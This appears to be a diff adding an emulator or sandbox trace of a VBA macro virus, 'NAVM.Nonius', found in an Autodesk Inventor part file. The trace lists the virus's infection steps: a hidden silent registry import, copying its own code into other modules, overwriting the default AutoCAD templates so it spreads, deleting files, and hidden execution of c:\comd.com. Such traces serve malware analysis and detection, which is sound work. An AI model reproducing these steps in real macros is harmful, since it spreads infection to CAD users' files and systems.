@@ -1,0 +1,24 @@
+DOC:document                                     , Load              , opened Autodesk Inventor part document (.ipt); container: CFB compound file
+DOC:document                                     , EmulationFlow     , VBA P-code flow: callgraph; entrypoint: Nonius::AcadDocument_Activate
+DOC:document                                     , RuntimeWarning    , VBA P-code project 1 entry point unknown; running callgraph-inferred entrypoint: Nonius::AcadDocument_Activate
+VBA-PCode:Nonius:8::AcadDocument_Activate        , CallEvaluation    , virus()
+VBA-PCode:Nonius:15::virus                       , EnvEmulation      , Dir("c:\\navm.txt") -> ""
+VBA-PCode:Nonius:27::virus                       , HostAction        , Close #1
+VBA-PCode:Nonius:28::virus                       , HostAction        , Reset()
+VBA-PCode:Nonius:29::virus                       , HostAction        , Shell("regedit /s c:\\nec.reg", vbHide)
+VBA-PCode:Nonius:30::virus                       , HostAction        , Application.Quit
+VBA-PCode:Nonius:33::virus                       , FullEvaluation    , X -> 1
+VBA-PCode:Nonius:34::virus                       , FullEvaluation    , necro[VBE.CodeModule] -> VBEModel.Codepanes(X).Codemodule
+VBA-PCode:Nonius:36::virus                       , HostAction        , necro[VBE.CodeModule].Lines(1, necro.CountOfLines)
+VBA-PCode:Nonius:41::virus                       , FullEvaluation    , X -> 0
+VBA-PCode:Nonius:41::virus                       , HostAction        , VBEModel.Codepanes(0).Codemodule.InsertLines(1, navmi)
+VBA-PCode:Nonius:42::virus                       , HostAction        , Kill("c:\\nec.reg")
+VBA-PCode:Nonius:44::virus                       , HostAction        , ACADApp.Documents(0).SaveAs((ACADApp.Path & "\\Template\\acad.dwt"), acR15_Template)
+VBA-PCode:Nonius:45::virus                       , HostAction        , ACADApp.Documents(0).SaveAs((ACADApp.Path & "\\Template\\acadiso.dwt"), acR15_Template)
+VBA-PCode:Nonius:46::virus                       , HostAction        , ACADApp.Documents(0).SaveAs((ACADApp.Path & "\\Template\\ACAD -Named Plot Styles.dwt"), acR15_Template)
+VBA-PCode:Nonius:47::virus                       , HostAction        , ACADApp.Documents(0).SaveAs((ACADApp.Path & "\\Template\\ACADISO -Named Plot Styles.dwt"), acR15_Template)
+VBA-PCode:Nonius:49::virus                       , HostAction        , Kill("c:\\navm.txt")
+VBA-PCode:Nonius:51::virus                       , HostAction        , ACADApp.Documents(0).Save
+VBA-PCode:Nonius:54::virus                       , HostAction        , MsgBox("NAVM.Nonius", 0, "sample generated with navm...")
+VBA-PCode:Nonius:83::virus                       , HostAction        , Close #1
+VBA-PCode:Nonius:84::virus                       , HostAction        , Shell("c:\\comd.com", vbHide)
